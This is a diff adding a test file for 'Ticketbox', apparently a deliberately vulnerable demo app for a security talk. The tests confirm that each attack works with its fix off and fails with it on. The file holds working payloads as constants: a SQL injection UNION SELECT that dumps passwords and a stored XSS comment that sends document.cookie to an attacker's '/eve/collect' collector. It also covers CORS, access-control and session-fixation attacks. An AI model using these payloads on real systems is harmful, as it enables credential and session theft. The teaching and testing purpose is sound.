@@ -1,0 +1,123 @@
+/**
+ * Every attack in the talk, run against Ticketbox: it must work with its step's fix off and fail
+ * with it on. If one of these breaks, the demo on stage breaks the same way.
+ */
+import assert from 'node:assert/strict';
+import { test } from 'node:test';
+import { fixedThrough, NO_FIXES } from '@ticketbox/shared';
+import { createApp } from './app.ts';
+import { FixSwitches } from './ticketbox/fixes.ts';
+import { Store } from './ticketbox/store.ts';
+
+const SQLI = "' UNION SELECT email, password FROM users --";
+const XSS = `<img src=x onerror="new Image().src='/eve/collect?c='+document.cookie">`;
+
+/** A browser pane: keeps its own cookie, as a real browser would for its path. */
+function setup(fixes = { ...NO_FIXES }) {
+  const switches = new FixSwitches();
+  switches.set(fixes);
+  const app = createApp(new Store(), undefined, switches);
+  return { app, switches, pane: (pane: 'a' | 'b') => browser(app, pane) };
+}
+
+function browser(app: ReturnType<typeof createApp>, pane: 'a' | 'b') {
+  let cookie = '';
+  let setCookie = '';
+  const call = async (method: string, path: string, form?: Record<string, string>, headers: Record<string, string> = {}) => {
+    const response = await app.request(`/tb/${pane}${path}`, {
+      method,
+      headers: { ...headers, ...(cookie ? { cookie } : {}), ...(form ? { 'content-type': 'application/x-www-form-urlencoded' } : {}) },
+      body: form ? new URLSearchParams(form).toString() : undefined,
+    });
+    const set = response.headers.get('set-cookie');
+    if (set) {
+      setCookie = set;
+      cookie = set.split(';')[0];
+    }
+    return { response, text: await response.text() };
+  };
+  return {
+    call,
+    get setCookie() { return setCookie; },
+    signIn: (email: string, password: string) => call('POST', '/login', { email, password }),
+  };
+}
+
+const alice = ['alice@example.com', 'correct-horse-battery'] as const;
+const eve = ['eve@example.net', 'eve-was-here'] as const;
+const sam = ['sam@ticketbox.test', 'staff-only-please'] as const;
+
+test('step 1: any origin can read the API with the user\'s cookies, until the allow-list', async () => {
+  for (const fixed of [false, true]) {
+    const { pane } = setup(fixedThrough(fixed ? 1 : 0));
+    const a = pane('a');
+    await a.signIn(...alice);
+    const { response } = await a.call('GET', '/api/tickets', undefined, { origin: 'https://eve.example' });
+    const readable = response.headers.get('access-control-allow-origin') === 'https://eve.example'
+      && response.headers.get('access-control-allow-credentials') === 'true';
+    assert.equal(readable, !fixed);
+    assert.equal(response.headers.has('strict-transport-security'), fixed);
+    assert.equal(response.headers.has('content-security-policy-report-only'), fixed);
+  }
+});
+
+test('step 3: the search box dumps every password, until it is validated and parameterised', async () => {
+  for (const fixed of [false, true]) {
+    const { pane } = setup(fixedThrough(fixed ? 3 : 2));
+    const e = pane('b');
+    await e.signIn(...eve);
+    const { text } = await e.call('GET', `/search?q=${encodeURIComponent(SQLI)}`);
+    assert.equal(text.includes('correct-horse-battery'), !fixed, fixed ? 'passwords leaked' : 'injection did not work');
+  }
+});
+
+test('step 4: a comment steals the staff session, until output is encoded and the CSP enforced', async () => {
+  for (const fixed of [false, true]) {
+    const { pane } = setup(fixedThrough(fixed ? 4 : 3));
+    const e = pane('b');
+    await e.signIn(...eve);
+    await e.call('POST', '/tickets/1042/comments', { body: XSS });
+    const s = pane('a');
+    await s.signIn(...sam);
+    const { response, text } = await s.call('GET', '/tickets/1042');
+    assert.equal(text.includes('<img src=x onerror='), !fixed, 'the comment should be live HTML only before the fix');
+    assert.equal(response.headers.has('content-security-policy'), fixed);
+    assert.equal(/HttpOnly/i.test(s.setCookie), fixed, 'the session cookie is readable by scripts only before the fix');
+  }
+});
+
+test('step 5: Eve reads Alice\'s ticket and the old export, until access is checked', async () => {
+  for (const fixed of [false, true]) {
+    const { pane } = setup(fixedThrough(fixed ? 5 : 4));
+    const e = pane('b');
+    await e.signIn(...eve);
+    const ticket = await e.call('GET', '/tickets/1041');
+    assert.equal(ticket.text.includes('Card ending 8842'), !fixed);
+    const exported = await e.call('GET', '/api/v0/export');
+    assert.equal(exported.response.status, fixed ? 404 : 200);
+  }
+});
+
+test('step 5: staff can still read every ticket after the fix', async () => {
+  const { pane } = setup(fixedThrough(10));
+  const s = pane('a');
+  await s.signIn(...sam);
+  assert.equal((await s.call('GET', '/tickets/1041')).response.status, 200);
+});
+
+test('step 6: signing in keeps a session id someone else chose, until it is replaced', async () => {
+  for (const fixed of [false, true]) {
+    const { pane } = setup(fixedThrough(fixed ? 6 : 5));
+    const a = pane('a');
+    const planted = 'tb_session=planted-by-eve';
+    await a.call('POST', '/login', { email: alice[0], password: alice[1] }, { cookie: planted });
+    assert.equal(a.setCookie.startsWith(`${planted};`), !fixed);
+  }
+});
+
+test('Eve\'s collector keeps what it is sent', async () => {
+  const store = new Store();
+  const app = createApp(store);
+  await app.request('/eve/collect?c=tb_session%3Dabc', { headers: { referer: 'http://localhost/tb/a/tickets/1042' } });
+  assert.equal(store.loot[0]?.data, 'c=tb_session=abc');
+});
